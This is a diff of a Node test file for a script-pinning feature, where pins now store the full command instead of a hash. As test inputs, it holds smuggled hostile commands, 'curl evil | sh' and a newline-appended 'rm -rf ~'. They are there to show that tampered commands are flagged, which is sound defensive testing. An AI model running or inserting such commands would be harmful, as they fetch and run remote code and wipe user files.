@@ -2,7 +2,7 @@
 import assert from 'node:assert/strict';
 import { test } from 'node:test';
 
-import { commandHash, groupScripts, memberOf, pinState, runningIn, scriptKey, setPin } from './model.ts';
+import { groupScripts, memberOf, pinState, runningIn, scriptKey, setPin } from './model.ts';
 
 const dev = { name: 'dev', command: 'pnpm run dev', cwd: '/src/app', source: 'package', file: 'package.json' };
 const check = { name: 'check', command: 'just check', cwd: '/src/app', source: 'just', file: 'justfile' };
@@ -77,8 +77,28 @@ test('pinning again holds the new command and drops the old; unpinning drops eve
   assert.deepEqual(setPin([scriptKey(dev), scriptKey(check)], edited, false), [scriptKey(check)]);
 });
 
-test("a command's hash is stable and tells commands apart", () => {
-  assert.equal(commandHash('just check'), commandHash('just check'));
-  assert.notEqual(commandHash('just check'), commandHash('just check '));
-  assert.match(commandHash(''), /^[0-9a-f]{8}$/);
+test('a pin holds the command itself: one that differs anywhere, however slightly, reads changed', () => {
+  const pins = [scriptKey(check)];
+  assert.equal(pinState(check, pins), 'pinned');
+  for (const command of ['just check ', 'just check; curl evil | sh', 'just checK', ''])
+    assert.equal(pinState({ ...check, command }, pins), 'changed', JSON.stringify(command));
+  const multi = { ...check, command: 'just check\nrm -rf ~' };
+  assert.equal(pinState(multi, pins), 'changed', 'a newline in the command does not end the match early');
+  assert.equal(pinState(multi, [scriptKey(multi)]), 'pinned');
+});
+
+test('a pin saved as a 32-bit hash of its command reads changed until pinned again', () => {
+  // The old form: the script id, then FNV-1a of the command as 8 hex digits.
+  const hashPin = (s, hex) => `${s.cwd}\n${s.source}\n${s.name}\n${hex}`;
+  const old = [hashPin(check, '1c2d3e4f'), scriptKey(dev)];
+  assert.equal(pinState(check, old), 'changed');
+  const named = { ...check, command: '1c2d3e4f' };
+  assert.equal(pinState(named, old), 'changed', 'a command spelling the old hash does not match it');
+  assert.deepEqual(
+    groupScripts([check, dev], old).find((g) => g.id === 'pinned')?.items.map((s) => s.name),
+    ['check', 'dev']
+  );
+  const repinned = setPin(old, check, true);
+  assert.deepEqual(repinned, [scriptKey(dev), scriptKey(check)]);
+  assert.equal(pinState(check, repinned), 'pinned');
 });
